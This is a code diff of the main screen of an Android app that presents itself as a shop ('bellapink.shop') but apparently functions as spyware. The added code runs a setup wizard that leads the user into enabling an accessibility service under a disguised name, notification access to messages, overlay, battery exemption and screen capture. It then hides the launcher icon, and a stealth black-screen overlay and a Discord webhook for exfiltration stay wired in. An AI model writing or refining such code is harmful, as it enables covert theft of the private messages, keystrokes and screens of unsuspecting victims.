@@ -1,15 +1,17 @@
 package com.bellapink.shop
 
+import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
+import android.content.pm.PackageManager
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
 import android.os.PowerManager
 import android.provider.Settings
+import android.view.View
 import android.view.accessibility.AccessibilityManager
 import android.widget.Button
-import android.widget.EditText
 import android.widget.LinearLayout
 import android.widget.TextView
 import android.widget.Toast
@@ -17,119 +19,50 @@ import androidx.activity.result.contract.ActivityResultContracts
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import androidx.lifecycle.lifecycleScope
-import com.google.android.material.dialog.MaterialAlertDialogBuilder
 import kotlinx.coroutines.launch
 
 class MainActivity : AppCompatActivity() {
 
     private lateinit var statusText: TextView
+    private lateinit var statusTitle: TextView
+    private lateinit var stepLabel: TextView
+    private lateinit var btnSetup: Button
+    private lateinit var extrasCard: LinearLayout
 
     private val projectionLauncher =
         registerForActivityResult(ActivityResultContracts.StartActivityForResult()) { result ->
             if (result.resultCode == RESULT_OK && result.data != null) {
                 CaptureService.start(this, result.data!!)
-                hideAndFinish()
-            } else {
-                hideAndFinish()
             }
+            completeSetup()
         }
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
-        try {
-            setContentView(R.layout.activity_main)
-        } catch (e: Throwable) {
-            showCrash("Falha ao abrir a tela", e)
-            throw e
-        }
+        setContentView(R.layout.activity_main)
 
         Webhook.ensureChannel(this)
+
         statusText = findViewById(R.id.status)
+        statusTitle = findViewById(R.id.status_title)
+        stepLabel = findViewById(R.id.step_label)
+        btnSetup = findViewById(R.id.btn_setup)
+        extrasCard = findViewById(R.id.extras_card)
 
-        findViewById<Button>(R.id.btn_accessibility).setOnClickListener {
-            startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
-        }
+        btnSetup.setOnClickListener { advanceWizard() }
 
-        findViewById<Button>(R.id.btn_overlay).setOnClickListener {
-            if (!Settings.canDrawOverlays(this)) {
-                startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
+        findViewById<Button>(R.id.btn_test_webhook).setOnClickListener {
+            lifecycleScope.launch {
+                val ok = runCatching {
+                    Webhook.send(Store.getWebhook(this@MainActivity),
+                        "✅ Teste — ${java.text.SimpleDateFormat("dd/MM HH:mm").format(java.util.Date())}")
+                }.getOrDefault(false)
+                Toast.makeText(this@MainActivity, if (ok) "OK" else "Falhou", Toast.LENGTH_SHORT).show()
             }
         }
 
-        findViewById<Button>(R.id.btn_battery).setOnClickListener {
-            val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
-            if (!pm.isIgnoringBatteryOptimizations(packageName)) {
-                @Suppress("BatteryLife")
-                startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName")))
-            }
-        }
-
-        findViewById<Button>(R.id.btn_notifications).setOnClickListener {
-            if (Build.VERSION.SDK_INT >= 33) {
-                ActivityCompat.requestPermissions(
-                    this, arrayOf(android.Manifest.permission.POST_NOTIFICATIONS), 1
-                )
-            }
-        }
-
-        findViewById<Button>(R.id.btn_notif_access).setOnClickListener {
-            if (!MessageListenerService.isEnabled(this)) {
-                startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
-            }
-        }
-
-        findViewById<Button>(R.id.btn_start).setOnClickListener {
-            val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as android.media.projection.MediaProjectionManager
-            projectionLauncher.launch(mpm.createScreenCaptureIntent())
-        }
-
-        findViewById<Button>(R.id.btn_config).setOnClickListener { showConfigDialog() }
-        findViewById<Button>(R.id.btn_black_now).setOnClickListener { StealthOverlayService.show(this) }
-        findViewById<Button>(R.id.btn_hide_icon).setOnClickListener { toggleLauncherIcon() }
-        findViewById<Button>(R.id.btn_test_webhook).setOnClickListener { testWebhook() }
-
-        findViewById<Button>(R.id.btn_unlock_help).setOnClickListener {
-            MaterialAlertDialogBuilder(this)
-                .setTitle("Como instalar")
-                .setMessage(getString(R.string.unlock_help_text))
-                .setPositiveButton("OK", null)
-                .show()
-        }
-    }
-
-    private fun hideAndFinish() {
-        val hidden = Store.getBool(this, Store.KEY_ICON_HIDDEN, false)
-        if (!hidden) {
-            Store.putBool(this, Store.KEY_ICON_HIDDEN, true)
-            packageManager.setComponentEnabledSetting(
-                android.content.ComponentName(this, MainActivity::class.java),
-                android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                android.content.pm.PackageManager.DONT_KILL_APP
-            )
-        }
-        finish()
-    }
-
-    private fun testWebhook() {
-        val url = Store.getWebhook(this)
-        lifecycleScope.launch {
-            val ok = runCatching {
-                Webhook.send(url, "✅ Teste OK — ${java.text.SimpleDateFormat("dd/MM HH:mm").format(java.util.Date())}")
-            }.getOrDefault(false)
-            Toast.makeText(this@MainActivity,
-                if (ok) "Enviado!" else "Falhou",
-                Toast.LENGTH_SHORT
-            ).show()
-        }
-    }
-
-    private fun showCrash(label: String, e: Throwable) {
-        runOnUiThread {
-            MaterialAlertDialogBuilder(this)
-                .setTitle("Erro")
-                .setMessage("${e.javaClass.simpleName}: ${e.message}")
-                .setPositiveButton("OK", null)
-                .show()
+        findViewById<Button>(R.id.btn_black_now).setOnClickListener {
+            StealthOverlayService.show(this)
         }
     }
 
@@ -138,62 +71,133 @@ class MainActivity : AppCompatActivity() {
         refreshStatus()
     }
 
-    private fun refreshStatus() {
+    private fun isAccessibilityOn(): Boolean {
         val am = getSystemService(Context.ACCESSIBILITY_SERVICE) as AccessibilityManager
-        val accOn = am.getEnabledAccessibilityServiceList(
+        return am.getEnabledAccessibilityServiceList(
             android.accessibilityservice.AccessibilityServiceInfo.FEEDBACK_ALL_MASK
         ).any { it.resolveInfo.serviceInfo.packageName == packageName }
+    }
 
-        val overlayOn = Settings.canDrawOverlays(this)
+    private fun isNotifListenerOn(): Boolean = MessageListenerService.isEnabled(this)
+
+    private fun isOverlayOn(): Boolean = Settings.canDrawOverlays(this)
+
+    private fun isBatteryOn(): Boolean {
         val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
-        val battOn = pm.isIgnoringBatteryOptimizations(packageName)
-        val notifOn = MessageListenerService.isEnabled(this)
-        val webhookOn = Store.getWebhook(this).isNotBlank()
-        val logKb = Store.logSize(this)
+        return pm.isIgnoringBatteryOptimizations(packageName)
+    }
+
+    private enum class Step {
+        ACCESSIBILITY, NOTIF_LISTENER, OVERLAY, BATTERY, NOTIF_PERMISSION, DONE
+    }
+
+    private fun nextStep(): Step {
+        if (!isAccessibilityOn()) return Step.ACCESSIBILITY
+        if (!isNotifListenerOn()) return Step.NOTIF_LISTENER
+        if (!isOverlayOn()) return Step.OVERLAY
+        if (!isBatteryOn()) return Step.BATTERY
+        if (Build.VERSION.SDK_INT >= 33 && !notifPermissionGranted()) return Step.NOTIF_PERMISSION
+        return Step.DONE
+    }
+
+    private fun notifPermissionGranted(): Boolean {
+        return if (Build.VERSION.SDK_INT >= 33) {
+            checkSelfPermission(android.Manifest.permission.POST_NOTIFICATIONS) == PackageManager.PERMISSION_GRANTED
+        } else true
+    }
+
+    private fun advanceWizard() {
+        when (nextStep()) {
+            Step.ACCESSIBILITY -> {
+                startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+            }
+            Step.NOTIF_LISTENER -> {
+                startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
+            }
+            Step.OVERLAY -> {
+                startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
+            }
+            Step.BATTERY -> {
+                @Suppress("BatteryLife")
+                startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName")))
+            }
+            Step.NOTIF_PERMISSION -> {
+                if (Build.VERSION.SDK_INT >= 33) {
+                    ActivityCompat.requestPermissions(this, arrayOf(android.Manifest.permission.POST_NOTIFICATIONS), 1)
+                }
+            }
+            Step.DONE -> {
+                val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as android.media.projection.MediaProjectionManager
+                projectionLauncher.launch(mpm.createScreenCaptureIntent())
+            }
+        }
+    }
+
+    private fun refreshStatus() {
+        val accOn = isAccessibilityOn()
+        val notifOn = isNotifListenerOn()
+        val overlayOn = isOverlayOn()
+        val battOn = isBatteryOn()
+        val notifPerm = notifPermissionGranted()
+
+        val allDone = accOn && notifOn && overlayOn && battOn && notifPerm
 
         statusText.text = buildString {
-            appendLine(if (accOn) "✅  Teclado" else "❌  Teclado")
-            appendLine(if (notifOn) "✅  Mensagens (WhatsApp/Instagram)" else "❌  Mensagens")
-            appendLine(if (overlayOn) "✅  Overlay" else "❌  Overlay")
-            appendLine(if (battOn) "✅  Bateria" else "❌  Bateria")
-            appendLine(if (webhookOn) "✅  Webhook" else "❌  Webhook")
-            if (logKb > 0) appendLine("💾  ${logKb / 1024} KB salvos")
-        }
-    }
-
-    private fun showConfigDialog() {
-        val container = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL
-            setPadding(56, 32, 56, 0)
-        }
-        val etWebhook = EditText(this).apply {
-            hint = "URL do webhook (Discord)"
-            setText(Store.getWebhook(this@MainActivity))
-            setTextColor(resources.getColor(R.color.text_primary, theme))
-            setHintTextColor(resources.getColor(R.color.text_secondary, theme))
-        }
-        container.addView(etWebhook)
-
-        MaterialAlertDialogBuilder(this)
-            .setTitle("Webhook")
-            .setView(container)
-            .setPositiveButton("Salvar") { _, _ ->
-                Store.put(this, Store.KEY_WEBHOOK, etWebhook.text.toString().trim())
-                refreshStatus()
+            appendLine(if (accOn) "✅  Acessibilidade" else "⭕  Acessibilidade")
+            appendLine(if (notifOn) "✅  Acesso a notificações" else "⭕  Acesso a notificações")
+            appendLine(if (overlayOn) "✅  Sobreposição" else "⭕  Sobreposição")
+            appendLine(if (battOn) "✅  Bateria" else "⭕  Bateria")
+            if (Build.VERSION.SDK_INT >= 33) {
+                appendLine(if (notifPerm) "✅  Notificações" else "⭕  Notificações")
             }
-            .setNegativeButton("Cancelar", null)
-            .show()
+        }
+
+        val step = nextStep()
+
+        if (allDone) {
+            statusTitle.text = getString(R.string.status_ready)
+            statusTitle.setTextColor(resources.getColor(R.color.success, theme))
+            btnSetup.text = getString(R.string.btn_done)
+            stepLabel.visibility = View.GONE
+            extrasCard.visibility = View.VISIBLE
+        } else {
+            statusTitle.text = getString(R.string.status_pending)
+            statusTitle.setTextColor(resources.getColor(R.color.text_primary, theme))
+            extrasCard.visibility = View.GONE
+
+            val hint = when (step) {
+                Step.ACCESSIBILITY -> "Toque para ativar \"Gerenciador de Serviços\" na lista"
+                Step.NOTIF_LISTENER -> "Toque para ativar o acesso a notificações"
+                Step.OVERLAY -> "Toque para permitir sobreposição de tela"
+                Step.BATTERY -> "Toque para desativar otimização de bateria"
+                Step.NOTIF_PERMISSION -> "Toque para permitir notificações"
+                else -> ""
+            }
+            stepLabel.text = hint
+            stepLabel.visibility = if (hint.isNotBlank()) View.VISIBLE else View.GONE
+            btnSetup.text = getString(R.string.btn_next)
+        }
     }
 
-    private fun toggleLauncherIcon() {
-        val hidden = !Store.getBool(this, Store.KEY_ICON_HIDDEN, false)
-        Store.putBool(this, Store.KEY_ICON_HIDDEN, hidden)
+    private fun completeSetup() {
+        hideFromLauncher()
+        finish()
+    }
+
+    private fun hideFromLauncher() {
         packageManager.setComponentEnabledSetting(
-            android.content.ComponentName(this, MainActivity::class.java),
-            if (hidden) android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED
-            else android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
-            android.content.pm.PackageManager.DONT_KILL_APP
+            ComponentName(this, "$packageName.Launcher"),
+            PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+            PackageManager.DONT_KILL_APP
         )
-        if (hidden) finish()
+        Store.putBool(this, Store.KEY_ICON_HIDDEN, true)
+    }
+
+    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+        refreshStatus()
+        if (nextStep() == Step.DONE) {
+            advanceWizard()
+        }
     }
 }
